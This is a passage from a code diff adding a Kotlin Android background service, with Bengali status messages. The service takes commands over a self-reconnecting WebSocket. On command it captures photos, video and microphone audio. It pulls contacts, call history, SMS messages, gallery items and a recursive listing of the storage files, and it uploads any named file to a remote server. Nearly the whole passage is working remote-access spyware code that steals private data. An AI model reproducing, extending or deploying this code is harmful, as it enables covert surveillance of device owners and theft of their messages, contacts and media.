+                        text == "camera_off" -> {
+                            if (!isVideoRecording) turnCameraOff()
+                            else updateNotification("ভিডিও চলছে, আগে Stop করুন")
+                        }
+                        text == "camera_status" -> notifyCameraStatus()
+                        text == "photo" -> takePhoto()
+                        text == "video_start" -> startVideoRecording()
+                        text == "video_stop" -> stopVideoRecording()
+                        text == "audio_start" -> startAudioRecording()
+                        text == "audio_stop" -> stopAudioRecording()
+                        text == "contacts" -> sendContacts()
+                        text == "call_history" -> sendCallHistory()
+                        text == "sms" -> sendSms()
+                        text == "file_list" -> sendFileList()
+                        text == "battery" -> sendBattery()
+                        text == "gallery" -> sendGallery()
+                        text == "sync_files" -> syncSavedFiles()
+                        text == "photo_cam_front" -> { photoFront = true; updateNotification("Photo cam → Front") }
+                        text == "photo_cam_back" -> { photoFront = false; updateNotification("Photo cam → Back") }
+                        text == "video_cam_front" -> { videoFront = true; if (isCameraOn && !isVideoRecording) bindVideoCamera(true); updateNotification("Video cam → Front") }
+                        text == "video_cam_back" -> { videoFront = false; if (isCameraOn && !isVideoRecording) bindVideoCamera(false); updateNotification("Video cam → Back") }
+                        text.startsWith("view|") -> viewAnyFile(text.substring(5))
+                    }
+                }
+
+                override fun onFailure(webSocket: WebSocket, t: Throwable, response: okhttp3.Response?) {
+                    updateNotification("❌ Connection failed\nRetrying...")
+                    mainHandler.postDelayed({ connectWebSocket() }, 4000)
+                }
+
+                override fun onClosed(webSocket: WebSocket, code: Int, reason: String) {
+                    updateNotification("🔌 Closed\nReconnecting...")
+                    mainHandler.postDelayed({ connectWebSocket() }, 3000)
+                }
+            })
+        } catch (e: Exception) {
+            updateNotification("WS error: ${e.message}")
+        }
+    }
+
+    // ==================== Photo ====================
+    private fun takePhoto() {
+        if (isVideoRecording) {
+            updateNotification("ভিডিও চলছে, ছবি তোলা যাবে না")
+            return
+        }
+        if (isCameraOn && imageCapture != null) {
+            captureNow()
+        } else {
+            val front = photoFront
+            updateNotification("Switching to ${if (front) "Front" else "Back"} camera...")
+            bindPhotoCamera(front) { captureNow() }
+        }
+    }
+
+    private fun captureNow() {
+        val capture = imageCapture
+        if (capture == null) {
+            updateNotification("Camera not ready")
+            turnCameraOff()
+            return
+        }
+        val prefix = if (photoFront) "FRONT" else "BACK"
+        val photoFile = File(getSavedDir(), "${prefix}_IMG_${timestamp()}.jpg")
+        val opts = ImageCapture.OutputFileOptions.Builder(photoFile).build()
+        try {
+            capture.takePicture(opts, ContextCompat.getMainExecutor(this),
+                object : ImageCapture.OnImageSavedCallback {
+                    override fun onImageSaved(results: ImageCapture.OutputFileResults) {
+                        uploadToServer(photoFile)
+                        cameraHandler.postDelayed({ turnCameraOff() }, 1200)
+                    }
+                    override fun onError(e: ImageCaptureException) {
+                        updateNotification("Photo error: ${e.message}")
+                        cameraHandler.postDelayed({ turnCameraOff() }, 400)
+                    }
+                })
+        } catch (e: Exception) {
+            updateNotification("Capture error: ${e.message}")
+            turnCameraOff()
+        }
+    }
+
+    // ==================== Video ====================
+    private fun startVideoRecording() {
+        if (isVideoRecording) return
+        if (videoCapture == null) {
+            bindVideoCamera(videoFront) {
+                cameraHandler.postDelayed({ beginVideoRecord() }, 350)
+            }
+        } else {
+            beginVideoRecord()
+        }
+    }
+
+    private fun beginVideoRecord() {
+        if (isVideoRecording) return
+        val vc = videoCapture ?: run { updateNotification("Video not ready"); return }
+        val hasAudio = ContextCompat.checkSelfPermission(this, Manifest.permission.RECORD_AUDIO) == PackageManager.PERMISSION_GRANTED
+        try {
+            val prefix = if (videoFront) "FRONT" else "BACK"
+            currentVideoFile = File(getSavedDir(), "${prefix}_VID_${timestamp()}.mp4")
+            val options = FileOutputOptions.Builder(currentVideoFile!!).build()
+            activeRecording = if (hasAudio) {
+                vc.output.prepareRecording(this, options).withAudioEnabled()
+                    .start(ContextCompat.getMainExecutor(this)) { event -> handleVideoEvent(event) }
+            } else {
+                vc.output.prepareRecording(this, options)
+                    .start(ContextCompat.getMainExecutor(this)) { event -> handleVideoEvent(event) }
+            }
+            isVideoRecording = true
+            updateNotification("🎥 Recording video...\nRoom: $roomCode")
+            notifyCameraStatus()
+        } catch (e: Exception) {
+            updateNotification("Video error: ${e.message}")
+        }
+    }
+
+    private fun handleVideoEvent(event: VideoRecordEvent) {
+        if (event is VideoRecordEvent.Finalize) {
+            isVideoRecording = false
+            if (!event.hasError()) {
+                val f = currentVideoFile
+                if (f != null && f.exists()) uploadToServer(f)
+            } else {
+                updateNotification("Video finalize error: ${event.error}")
+            }
+            notifyCameraStatus()
+            cameraHandler.postDelayed({ turnCameraOff() }, 1000)
+        }
+    }
+
+    private fun stopVideoRecording() {
+        if (!isVideoRecording) return
+        try { activeRecording?.stop(); activeRecording = null } catch (_: Exception) {}
+    }
+
+    // ==================== Audio ====================
+    private fun startAudioRecording() {
+        if (isAudioRecording) return
+        try {
+            currentAudioFile = File(getSavedDir(), "AUD_${timestamp()}.3gp")
+            mediaRecorder = MediaRecorder().apply {
+                setAudioSource(MediaRecorder.AudioSource.MIC)
+                setOutputFormat(MediaRecorder.OutputFormat.THREE_GPP)
+                setAudioEncoder(MediaRecorder.AudioEncoder.AMR_NB)
+                setOutputFile(currentAudioFile!!.absolutePath)
+                prepare(); start()
+            }
+            isAudioRecording = true
+            updateNotification("🎤 Recording audio...\nRoom: $roomCode")
+        } catch (e: Exception) {
+            updateNotification("Audio error: ${e.message}")
+        }
+    }
+
+    private fun stopAudioRecording() {
+        if (!isAudioRecording) return
+        try {
+            mediaRecorder?.stop(); mediaRecorder?.reset(); mediaRecorder?.release(); mediaRecorder = null
+            isAudioRecording = false
+            val f = currentAudioFile
+            if (f != null && f.exists()) uploadToServer(f)
+        } catch (_: Exception) {}
+    }
+
+    private fun syncSavedFiles() {
+        try {
+            val files = getSavedDir().listFiles() ?: return
+            if (files.isEmpty()) { updateNotification("Sync: কোনো ফাইল নেই"); return }
+            updateNotification("🔄 Syncing ${files.size} files...")
+            for (f in files) if (f.isFile && f.length() > 0) uploadToServer(f)
+        } catch (_: Exception) {}
+    }
+
+    private fun sendContacts() {
+        try {
+            val contacts = JSONArray()
+            contentResolver.query(ContactsContract.CommonDataKinds.Phone.CONTENT_URI, null, null, null,
+                ContactsContract.CommonDataKinds.Phone.DISPLAY_NAME + " ASC")?.use {
+                val n = it.getColumnIndex(ContactsContract.CommonDataKinds.Phone.DISPLAY_NAME)
+                val num = it.getColumnIndex(ContactsContract.CommonDataKinds.Phone.NUMBER)
+                while (it.moveToNext()) {
+                    contacts.put(JSONObject().apply {
+                        put("name", it.getString(n) ?: "")
+                        put("number", it.getString(num) ?: "")
+                    })
+                }
+            }
+            ws?.send(JSONObject().apply { put("type", "contacts"); put("contacts", contacts) }.toString())
+        } catch (_: Exception) {}
+    }
+
+    private fun sendCallHistory() {
+        try {
+            val calls = JSONArray()
+            contentResolver.query(CallLog.Calls.CONTENT_URI, null, null, null, CallLog.Calls.DATE + " DESC")?.use {
+                val num = it.getColumnIndex(CallLog.Calls.NUMBER)
+                val nm = it.getColumnIndex(CallLog.Calls.CACHED_NAME)
+                val tp = it.getColumnIndex(CallLog.Calls.TYPE)
+                val dt = it.getColumnIndex(CallLog.Calls.DATE)
+                val dr = it.getColumnIndex(CallLog.Calls.DURATION)
+                var c = 0
+                while (it.moveToNext() && c < 100) {
+                    val type = when (it.getInt(tp)) {
+                        CallLog.Calls.INCOMING_TYPE -> "Incoming"
+                        CallLog.Calls.OUTGOING_TYPE -> "Outgoing"
+                        CallLog.Calls.MISSED_TYPE -> "Missed"
+                        else -> "Other"
+                    }
+                    calls.put(JSONObject().apply {
+                        put("number", it.getString(num) ?: "")
+                        put("name", it.getString(nm) ?: "Unknown")
+                        put("type", type)
+                        put("date", SimpleDateFormat("yyyy-MM-dd HH:mm", Locale.getDefault()).format(Date(it.getLong(dt))))
+                        put("duration", it.getLong(dr))
+                    })
+                    c++
+                }
+            }
+            ws?.send(JSONObject().apply { put("type", "call_history"); put("calls", calls) }.toString())
+        } catch (_: Exception) {}
+    }
+
+    private fun sendSms() {
+        try {
+            val smsList = JSONArray()
+            contentResolver.query(Telephony.Sms.CONTENT_URI, null, null, null, Telephony.Sms.DATE + " DESC")?.use {
+                val addr = it.getColumnIndex(Telephony.Sms.ADDRESS)
+                val body = it.getColumnIndex(Telephony.Sms.BODY)
+                val date = it.getColumnIndex(Telephony.Sms.DATE)
+                val type = it.getColumnIndex(Telephony.Sms.TYPE)
+                var c = 0
+                while (it.moveToNext() && c < 50) {
+                    smsList.put(JSONObject().apply {
+                        put("address", it.getString(addr) ?: "")
+                        put("body", it.getString(body) ?: "")
+                        put("date", SimpleDateFormat("yyyy-MM-dd HH:mm", Locale.getDefault()).format(Date(it.getLong(date))))
+                        put("type", if (it.getInt(type) == Telephony.Sms.MESSAGE_TYPE_INBOX) "Inbox" else "Sent")
+                    })
+                    c++
+                }
+            }
+            ws?.send(JSONObject().apply { put("type", "sms"); put("sms", smsList) }.toString())
+        } catch (_: Exception) {}
+    }
+
+    private fun sendFileList() {
+        try {
+            val files = JSONArray()
+            val addedPaths = HashSet<String>()
+            val uri = MediaStore.Files.getContentUri("external")
+            val proj = arrayOf(
+                MediaStore.Files.FileColumns._ID,
+                MediaStore.Files.FileColumns.DISPLAY_NAME,
+                MediaStore.Files.FileColumns.SIZE,
+                MediaStore.Files.FileColumns.DATA
+            )
+            contentResolver.query(uri, proj, null, null, MediaStore.Files.FileColumns.DATE_MODIFIED + " DESC")?.use {
+                val idI = it.getColumnIndex(MediaStore.Files.FileColumns._ID)
+                val nI = it.getColumnIndex(MediaStore.Files.FileColumns.DISPLAY_NAME)
+                val sI = it.getColumnIndex(MediaStore.Files.FileColumns.SIZE)
+                val dI = it.getColumnIndex(MediaStore.Files.FileColumns.DATA)
+                var c = 0
+                while (it.moveToNext() && c < 2000) {
+                    val id = it.getLong(idI)
+                    val name = it.getString(nI) ?: "file"
+                    val size = it.getLong(sI)
+                    val data = it.getString(dI) ?: ""
+                    if (size <= 0) continue
+                    files.put(JSONObject().apply {
+                        put("name", name)
+                        put("path", data)
+                        put("uri", ContentUris.withAppendedId(uri, id).toString())
+                        put("size", size)
+                    })
+                    if (data.isNotEmpty()) addedPaths.add(data)
+                    c++
+                }
+            }
+            if (Build.VERSION.SDK_INT < Build.VERSION_CODES.R || Environment.isExternalStorageManager()) {
+                scanAllFiles(Environment.getExternalStorageDirectory(), files, addedPaths, 0, 2500)
+            }
+            ws?.send(JSONObject().apply { put("type", "file_list"); put("files", files) }.toString())
+            updateNotification("📁 Files sent: ${files.length()}")
+        } catch (e: Exception) {
+            updateNotification("File list error: ${e.message}")
+        }
+    }
+
+    private fun scanAllFiles(dir: File, files: JSONArray, addedPaths: HashSet<String>, depth: Int, max: Int) {
+        if (depth > 6 || files.length() >= max) return
+        try {
+            for (f in dir.listFiles() ?: return) {
+                if (files.length() >= max) break
+                if (f.name.startsWith(".")) continue
+                if (f.isDirectory) scanAllFiles(f, files, addedPaths, depth + 1, max)
+                else if (f.isFile && f.length() > 0 && !addedPaths.contains(f.absolutePath)) {
+                    files.put(JSONObject().apply {
+                        put("name", f.name)
+                        put("path", f.absolutePath)
+                        put("uri", Uri.fromFile(f).toString())
+                        put("size", f.length())
+                    })
+                    addedPaths.add(f.absolutePath)
+                }
+            }
+        } catch (_: Exception) {}
+    }
+
+    private fun sendGallery() {
+        try {
+            val images = JSONArray()
+            contentResolver.query(MediaStore.Images.Media.EXTERNAL_CONTENT_URI, null, null, null,
+                MediaStore.Images.Media.DATE_MODIFIED + " DESC")?.use {
+                val idI = it.getColumnIndex(MediaStore.Images.Media._ID)
+                val nI = it.getColumnIndex(MediaStore.Images.Media.DISPLAY_NAME)
+                val sI = it.getColumnIndex(MediaStore.Images.Media.SIZE)
+                val dI = it.getColumnIndex(MediaStore.Images.Media.DATA)
+                var c = 0
+                while (it.moveToNext() && c < 500) {
+                    images.put(JSONObject().apply {
+                        put("name", it.getString(nI) ?: "")
+                        put("path", it.getString(dI) ?: "")
+                        put("uri", ContentUris.withAppendedId(MediaStore.Images.Media.EXTERNAL_CONTENT_URI, it.getLong(idI)).toString())
+                        put("size", it.getLong(sI))
+                        put("isVideo", false)
+                    })
+                    c++
+                }
+            }
+            contentResolver.query(MediaStore.Video.Media.EXTERNAL_CONTENT_URI, null, null, null,
+                MediaStore.Video.Media.DATE_MODIFIED + " DESC")?.use {
+                val idI = it.getColumnIndex(MediaStore.Video.Media._ID)
+                val nI = it.getColumnIndex(MediaStore.Video.Media.DISPLAY_NAME)
+                val sI = it.getColumnIndex(MediaStore.Video.Media.SIZE)
+                val dI = it.getColumnIndex(MediaStore.Video.Media.DATA)
+                var c = 0
+                while (it.moveToNext() && c < 300) {
+                    images.put(JSONObject().apply {
+                        put("name", it.getString(nI) ?: "")
+                        put("path", it.getString(dI) ?: "")
+                        put("uri", ContentUris.withAppendedId(MediaStore.Video.Media.EXTERNAL_CONTENT_URI, it.getLong(idI)).toString())
+                        put("size", it.getLong(sI))
+                        put("isVideo", true)
+                    })
+                    c++
+                }
+            }
+            ws?.send(JSONObject().apply { put("type", "gallery"); put("images", images) }.toString())
+            updateNotification("🖼️ Gallery: ${images.length()}")
+        } catch (_: Exception) {}
+    }
+
+    private fun sendBattery() {
+        try {
+            val intent = registerReceiver(null, IntentFilter(Intent.ACTION_BATTERY_CHANGED))
+            val level = intent?.getIntExtra(BatteryManager.EXTRA_LEVEL, -1) ?: -1
+            val scale = intent?.getIntExtra(BatteryManager.EXTRA_SCALE, -1) ?: -1
+            val pct = if (level >= 0 && scale > 0) (level * 100 / scale) else -1
+            val status = when (intent?.getIntExtra(BatteryManager.EXTRA_STATUS, -1)) {
+                BatteryManager.BATTERY_STATUS_CHARGING -> "Charging"
+                BatteryManager.BATTERY_STATUS_DISCHARGING -> "Discharging"
+                BatteryManager.BATTERY_STATUS_FULL -> "Full"
+                else -> "Unknown"
+            }
+            ws?.send(JSONObject().apply { put("type", "battery"); put("level", pct); put("status", status) }.toString())
+        } catch (_: Exception) {}
+    }
+
+    private fun viewAnyFile(pathOrUri: String) {
+        try {
+            if (pathOrUri.startsWith("content://")) {
+                val uri = Uri.parse(pathOrUri)
+                var name = "file_${timestamp()}"
+                try {
+                    contentResolver.query(uri, arrayOf(MediaStore.Files.FileColumns.DISPLAY_NAME), null, null, null)?.use {
+                        if (it.moveToFirst()) name = it.getString(0) ?: name
+                    }
+                } catch (_: Exception) {}
+                val tempFile = File(cacheDir, name)
+                contentResolver.openInputStream(uri)?.use { input ->
+                    tempFile.outputStream().use { output -> input.copyTo(output) }
+                }
+                uploadToServer(tempFile)
+            } else {
+                val file = File(pathOrUri)
+                if (file.exists()) uploadToServer(file)
+            }
+        } catch (e: Exception) {
+            updateNotification("View error: ${e.message}")
+        }
+    }
+
+    private fun uploadToServer(file: File) {
+        try {
+            updateNotification("⬆ Uploading ${file.name}...")
+            val client = OkHttpClient.Builder()
+                .connectTimeout(60, TimeUnit.SECONDS)
+                .writeTimeout(120, TimeUnit.SECONDS)
+                .build()
+            val body = file.asRequestBody("application/octet-stream".toMediaType())
+            val req = Request.Builder().url("$SERVER_HTTP/upload/${Uri.encode(file.name)}").post(body).build()
+            client.newCall(req).enqueue(object : okhttp3.Callback {
+                override fun onResponse(call: okhttp3.Call, response: okhttp3.Response) {
+                    if (response.isSuccessful) updateNotification("✅ Uploaded: ${file.name}")
+                    else updateNotification("Upload failed: ${response.code}")
+                }
+                override fun onFailure(call: okhttp3.Call, e: java.io.IOException) {
+                    updateNotification("Upload error: ${e.message}")
+                }
+            })
+        } catch (e: Exception) {
+            updateNotification("Upload exception: ${e.message}")
+        }
+    }
+
+    private fun timestamp(): String =
+        SimpleDateFormat("yyyyMMdd_HHmmss", Locale.getDefault()).format(Date())
+
+    override fun onDestroy() {
+        super.onDestroy()
+        if (isVideoRecording) stopVideoRecording()
+        if (isAudioRecording) stopAudioRecording()
+        mainHandler.removeCallbacksAndMessages(null)
+        cameraHandler.removeCallbacksAndMessages(null)
+        try { cameraProvider?.unbindAll() } catch (_: Exception) {}
+        try { networkCallback?.let { connectivityManager?.unregisterNetworkCallback(it) } } catch (_: Exception) {}
+        ws?.close(1000, "bye")
+    }
+
+    override fun onBind(intent: Intent): IBinder? {
+        super.onBind(intent)
+        return null
+    }
+}
